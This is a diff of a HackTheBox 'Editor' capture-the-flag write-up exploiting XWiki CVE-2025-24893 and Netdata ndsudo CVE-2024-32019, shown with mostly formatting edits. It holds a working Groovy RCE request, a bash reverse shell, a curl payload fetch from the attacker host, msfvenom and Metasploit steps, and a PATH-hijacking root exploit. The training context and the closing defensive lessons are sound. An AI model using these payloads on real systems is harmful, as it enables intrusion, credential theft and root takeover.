@@ -1,15 +1,23 @@
 ---
 title: "HackTheBox - Editor"
-date: 2025-12-21 00:00:00 +0800
-categories: [HackTheBox - Easy Machines]
-tags: [HackTheBox CTFs]
+type: ctf
+event: HackTheBox
+category: Linux
+difficulty: Easy
+date: 2025-12-21
+status: Published
+tags: [xwiki, rce, cve-2025-24893, cve-2024-32019, privilege-escalation, linux]
+summary: An outdated XWiki instance yields RCE and reused credentials, then a PATH-hijacking bug in netdata's ndsudo escalates to root.
 ---
 
-Editor is an easy-difficulty Linux machine that requires identifying vulnerable services to gain an initial foothold. An outdated instance of XWiki is exposed and vulnerable to remote code execution, which is leveraged to obtain a reverse shell on the target. Post-exploitation enumeration of XWiki configuration files reveals reusable credentials, which are successfully used to authenticate to the SSH service as another user. From there, standard Linux privilege escalation checks uncover an untrusted search path vulnerability, allowing escalation to root.
+## Challenge
+
+Editor is an easy-difficulty Linux machine that requires identifying vulnerable services to gain an initial foothold. An outdated instance of XWiki is exposed and vulnerable to remote code execution, which is leveraged to obtain a reverse shell on the target. Post-exploitation enumeration of XWiki configuration files reveals reusable credentials, which are successfully used to authenticate to the SSH service as another user. From there, standard Linux privilege escalation checks uncover an untrusted search path vulnerability, allowing escalation to root. Goal: obtain the user and root flags.
 
 ---
 
-## 1. Enumeration Phase
+## Recon
+
 #### Host Discovery
 
 We start with enumerating the target. Before starting my service scans, I always run a `ping` request *(ICMP Echo Requests)* to the target. We can see this below.
@@ -21,8 +29,7 @@ PING 10.10.11.80 (10.10.11.80) 56(84) bytes of data.
 64 bytes from 10.10.11.80: icmp_seq=2 ttl=63 time=310 ms
 ```
 
-We can see that we receive an *ICMP Echo Reply* from the target indicating that the target is 
-reachable.
+We can see that we receive an *ICMP Echo Reply* from the target indicating that the target is reachable.
 
 ---
 
@@ -123,7 +130,9 @@ We can then begin to manually enumerate the `wiki.editor.htb` endpoint.
 
 ---
 
-## 2. Pre-Exploitation Phase
+## Exploitation
+
+#### Vulnerability Research
 
 After completing thorough enumeration, the next step is to leverage our findings for potential exploits. I always start by running `searchsploit` on all discovered services to identify known vulnerabilities. In this case, the key targets are `XWiki Debian 15.10.8` and `Jetty 10.0.20`. Here are some relevant results from `searchsploit`:
 
@@ -164,14 +173,16 @@ For deeper insight on CVE-2025-24893, these resources are invaluable:
 - [NVD Entry](https://nvd.nist.gov/vuln/detail/CVE-2025-24893)
 - [Exploit-DB: 52429](https://www.exploit-db.com/exploits/52429)
 
-To verify if the exploit works, you can send a crafted request to the target’s XWiki instance that uses the **SolrSearch** macro to execute arbitrary commands. Here’s an example URL:
+#### Confirming RCE
+
+To verify if the exploit works, you can send a crafted request to the target's XWiki instance that uses the **SolrSearch** macro to execute arbitrary commands. Here's an example URL:
 
 ```shell
 http://wiki.editor.htb/xwiki/bin/get/Main/SolrSearch?media=rss&text=%7D%7D%7D%7B%7Basync%20async%3Dfalse%7D%7D%7B%7Bgroovy%7D%7Dprintln(println%28%22id%22.execute%28%29.text%29)%7B%7B%2Fgroovy%7D%7D%7B%7B%2Fasync%7D%7D
 ```
 
 - `http://wiki.editor.htb/xwiki` is the target URL.
-- The payload exploits the SolrSearch macro’s Groovy execution to run system commands.
+- The payload exploits the SolrSearch macro's Groovy execution to run system commands.
 - The key part: `println("id".execute().text)` runs the `id` command on the target.
 
 Running this request returned the expected output of the `id` command on the target, confirming successful remote code execution.
@@ -180,9 +191,7 @@ Running this request returned the expected output of the `id` command on the tar
 
 Notice the yellow which contains the output of the `id` command on the target machine.
 
----
-
-## 3. Exploitation Phase
+#### Gaining a Shell
 
 Now that we have confirmed a working exploit, let's try to use it to get shell on the target. Attempting to run reverse shells through the URL didn't result in anything so I decided to send a reverse shell script to the target by following the below steps:
 
@@ -195,7 +204,7 @@ Now that we have confirmed a working exploit, let's try to use it to get shell o
 bash -i >& /dev/tcp/10.10.14.1/4444 0>&1
 ```
 
-Replace `10.10.14.1` with your attacker machine IP and `4444` with the port you’ll listen on.
+Replace `10.10.14.1` with your attacker machine IP and `4444` with the port you'll listen on.
 
 3. Start a Python HTTP Server on attacker host:
 
@@ -203,7 +212,7 @@ Replace `10.10.14.1` with your attacker machine IP and `4444` with the port you�
 python3 -m http.server 80
 ```
 
-4. Pull the `shell.sh` file into the `/tmp` directory on the target machine. Do this using the RCE vulnerability we found earlier using the something like the below command:
+4. Pull the `shell.sh` file into the `/tmp` directory on the target machine. Do this using the RCE vulnerability we found earlier using something like the below command:
 
 ```shell
 curl 10.10.14.1/shell.sh -o /tmp/shell.sh
@@ -233,9 +242,7 @@ export SHELL=/bin/bash
 
 With the shell stabilized, I was ready to move on.
 
----
-
-## 4. Post-Exploitation Phase
+#### Post-Exploitation - Credential Hunting
 
 After gaining a foothold, I started hunting for useful credentials and stumbled upon the `hibernate.cfg.xml` file, which revealed database connection details including passwords:
 
@@ -269,7 +276,7 @@ I then tried these on SSH and the XWiki login page but no luck.
 
 ![Description](assets/HTB - Editor CTF - img4.png)
 
-I then returned to the reverse shell I had and decided to enumerate for more users by check the `/home` folder.
+I then returned to the reverse shell I had and decided to enumerate for more users by checking the `/home` folder.
 
 ```shell
 xwiki@editor:/usr/lib/xwiki-jetty$ ls /home
@@ -285,13 +292,9 @@ The output returned a user named `oliver`. I attempted SSH login as `oliver` usi
 ssh oliver@10.10.11.80
 ```
 
-This ended up working. Yay! we got in as Oliver. 
+This ended up working. Yay, we got in as Oliver. Running `ls` in the current working directory for Oliver returned the `user.txt` file, which contained the user flag.
 
-Running `ls` in the Current Working Directory for Oliver retuned the `user.txt` file which contained the User Flag.
-
----
-
-## 5. Linux Privilege Escalation
+#### Privilege Escalation - CVE-2024-32019
 
 During privilege escalation enumeration, I noticed the user `oliver` belongs to the `netdata` group:
 
@@ -300,7 +303,7 @@ oliver@editor:~$ id
 uid=1000(oliver) gid=1000(oliver) groups=1000(oliver),999(netdata)
 ```
 
-The `oliver` user is part of the `netdata` group. I noted this down and continued enumerating until I found that the host is running a few local instances of different services. 
+I noted this down and continued enumerating until I found that the host is running a few local instances of different services. 
 
 ```shell
 oliver@editor:~$ netstat -ltp 
@@ -318,34 +321,29 @@ tcp6       0      0 localhost:8079          [::]:*                  LISTEN
 ...
 ```
 
-I decided to do a Local Port Forward via SSH by exposing the local service running on port 19999 on the target host to my attacker machine.
+I decided to do a local port forward via SSH by exposing the local service running on port 19999 on the target host to my attacker machine.
 
 ```shell
 ssh -L 19999:localhost:19999 oliver@editor.htb
 ```
 
-After setting up the Local Port Forward, I then navigate to the `localhost:19999` service on my attacker machine and get the below web page:
+After setting up the local port forward, I then navigate to the `localhost:19999` service on my attacker machine and get the below web page:
 
 ![Description](assets/HTB - Editor CTF - img5.png)
 
-This seems to be an instance of Netdata which is a distributed, real-time observability platform that monitors metrics and logs from systems and applications. After manually enumerating the web application, I came across an alert that mentions a Critical Severity issue where an upgrade to a newer version needs to happen.
+This seems to be an instance of Netdata, a distributed, real-time observability platform that monitors metrics and logs from systems and applications. After manually enumerating the web application, I came across an alert that mentions a critical severity issue where an upgrade to a newer version needs to happen.
 
 ![Description](assets/HTB - Editor CTF - img6.png)
 
-Seeing this, I made note of the version running (`Netdata v1.45.2 `) and decided to look online for any vulnerabilities affecting this version. Research showed this version is vulnerable to **CVE-2024-32019**, a local privilege escalation bug. The vulnerability centers on `ndsudo`, a root-owned SUID binary. Although `ndsudo` restricts which external commands it runs, it uses the `PATH` environment variable insecurely, meaning an attacker can control where it looks for commands.
+Seeing this, I made note of the version running (`Netdata v1.45.2`) and decided to look online for any vulnerabilities affecting this version. Research showed this version is vulnerable to **CVE-2024-32019**, a local privilege escalation bug. The vulnerability centers on `ndsudo`, a root-owned SUID binary. Although `ndsudo` restricts which external commands it runs, it uses the `PATH` environment variable insecurely, meaning an attacker can control where it looks for commands.
 
----
+With all the above in mind, I ran the **CVE-2024-32019** exploit using two different methods, both of which gave me a root shell.
 
-
-## 6. Root Exploitation Phase
-
-With all the above in mind, I attempt to run the **CVE-2024-32019** exploits I've gathered through research, I performed 2 methods which both gave me a root shell.
-
-#### Method 1: Metasploit Module for CVE-2024-32019
+**Method 1: Metasploit Module for CVE-2024-32019**
 
 **Source**: https://www.rapid7.com/db/modules/exploit/linux/local/ndsudo_cve_2024_32019/
 
-First I attempt to get a remote session to the target as the module will need us to have an existing session to the target to work. This is done by doing the following:
+First I attempt to get a remote session to the target, as the module needs us to have an existing session to the target to work.
 
 1. Run the below commands in order.
 
@@ -358,7 +356,7 @@ set ExitOnSession false
 run -j
 ```
 
-2. Then generate a Linux x64 payload using `msfsvenom`
+2. Then generate a Linux x64 payload using `msfvenom`
 
 ```shell
 msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<YOUR_IP> LPORT=4444 -f elf -o shell.elf
@@ -382,8 +380,7 @@ scp shell.elf user@target:/tmp/
 ./tmp/shell.elf
 ```
 
-
-After following the above steps, I was able to get a Meterpreter session to the Target Hosts on Metasploit. I then go into the session established by running `sessions -i 1`. Once in the session. I background the session using `background` and set up the **CVE-2024-32019** Metasploit Module by running all the below in order.
+After following the above steps, I was able to get a Meterpreter session to the target host on Metasploit. I then go into the session established by running `sessions -i 1`. Once in the session, I background the session using `background` and set up the **CVE-2024-32019** Metasploit module by running all the below in order.
 
 ```shell
 use exploit/linux/local/ndsudo_cve_2024_32019
@@ -395,9 +392,9 @@ set LPORT 4445
 exploit
 ```
 
-*Remember to set the `NdsudoPath` as the Target doesn't have `ndsudo` in the typical default path.* 
+*Remember to set the `NdsudoPath` as the target doesn't have `ndsudo` in the typical default path.* 
 
-After running `exploit` I got a root shell on the Target Host and was able to get the root flag!
+After running `exploit` I got a root shell on the target host and was able to get the root flag!
 
 ```shell
 meterpreter > getuid
@@ -425,13 +422,11 @@ meterpreter > cat /root/root.txt
 [flag]
 ```
 
----
+**Method 2: Manual Exploitation of CVE-2024-32019**
 
-#### Method 2: Manual Exploitation of CVE-2024-32019
+This is another method of getting a root shell on the target host, performed manually. First, some background: `ndsudo` is a SUID binary that runs with root privileges. It allows execution of specific whitelisted commands. Instead of using absolute paths for commands, it searches the `PATH` environment variable. An attacker can manipulate `PATH` to point to malicious executables, so when `ndsudo` executes a command, it runs the attacker's version as root. This is a basic `PATH` manipulation privilege escalation vector, also called `PATH` hijacking.
 
-This is another method of getting a root shell on the target host. We will manually perform the exploit. First we need to remember some things. `ndsudo` is a SUID binary that runs with root privileges. It allows execution of specific whitelisted commands. Instead of using absolute paths for commands, it searches the `PATH` environment variable. Attacker can manipulate `PATH` to point to malicious executables. When `ndsudo` executes a command, it runs the attacker's version as root.
-
-This is a basic `PATH` manipulation Privilege Escalation vector, also called `PATH` hijacking. Firstly, we locate the `ndsudo` binary using the below
+Firstly, we locate the `ndsudo` binary using the below:
 
 ```shell
 find /opt/netdata -iname ndsudo -exec ls -la {} \;
@@ -444,15 +439,15 @@ The output shows us the following details:
 - Group: `netdata`
 - Only owner and group members can execute
 
-If we recall, the `oliver` user is spart of the `netdata` group so we can execute this binary. I then run the below to understand what we can do with the binary:
+If we recall, the `oliver` user is part of the `netdata` group, so we can execute this binary. I then run the below to understand what we can do with the binary:
 
 ```shell
 /opt/netdata/usr/libexec/netdata/plugins.d/ndsudo --help
 ```
 
-`ndsudo` allows us to execute to run commands that use other binaries. I use the `nvme` binary ass my target. I perform all the below.
+`ndsudo` allows us to run commands that use other binaries. I use the `nvme` binary as my target.
 
-1. I navigate to `/dev/shm` to create my malicious binary. This folder is World-writeable so perfect to use for this attack.
+1. I navigate to `/dev/shm` to create my malicious binary. This folder is world-writeable, so it's perfect to use for this attack.
 
 2. I then create the malicious binary using `nano nvme` and add the below contents into the file:
 
@@ -469,10 +464,9 @@ os.system('/bin/bash')
 - `os.setuid(0)`: Set user ID to 0 (root)
 - `os.system('/bin/bash')`: Execute bash shell with root privileges
 
-
 3. I then make the script executable by running `chmod +x nvme`.
 
-4. I then modify the `PATH` environment variable to include the `/dev/shm` in the beginning:
+4. I then modify the `PATH` environment variable to include `/dev/shm` at the beginning:
 
 ```shell
 export PATH=/dev/shm:$PATH
@@ -488,21 +482,29 @@ which nvme
 # /dev/shm/nvme
 ```
 
-We are now ready to perform the exploit. I simply run the below command and I get an root shell:
+We are now ready to perform the exploit. I simply run the below command and get a root shell:
 
 ```shell
 /opt/netdata/usr/libexec/netdata/plugins.d/ndsudo nvme-list
 ```
 
-YAY!! We are root and I'm able to get the root flag.
-
-
----
----
-## Conclusion
-
-This was a really good Linux box that helped me get more comfortable with all the basics.
+We are root, and I'm able to get the root flag.
 
 ![Description](assets/HTB - Editor CTF - img7.png)
 
 ---
+
+## Flag
+
+- **user.txt** - obtained after SSH login as `oliver` via the credentials reused from the XWiki `hibernate.cfg.xml` configuration file.
+- **root.txt** - obtained after escalating to root via CVE-2024-32019 (`ndsudo` PATH hijacking), confirmed with both the Metasploit module and the manual method.
+
+---
+
+## Lessons learned
+
+- Keep third-party applications like XWiki patched; CVE-2025-24893 was an unauthenticated RCE affecting a version still widely deployed.
+- Never reuse credentials across services. The database password found in `hibernate.cfg.xml` worked directly as an SSH password for another user.
+- Config files containing plaintext credentials (`hibernate.cfg.xml` here) should be locked down and excluded from world-readable locations.
+- SUID binaries that resolve helper commands via `PATH` instead of absolute paths are a classic privilege escalation vector (CVE-2024-32019 in `ndsudo`); always validate `PATH` usage in root-owned SUID tools.
+- Group membership (`netdata` here) can be just as significant as direct SUID ownership when it grants execute access to a vulnerable binary.
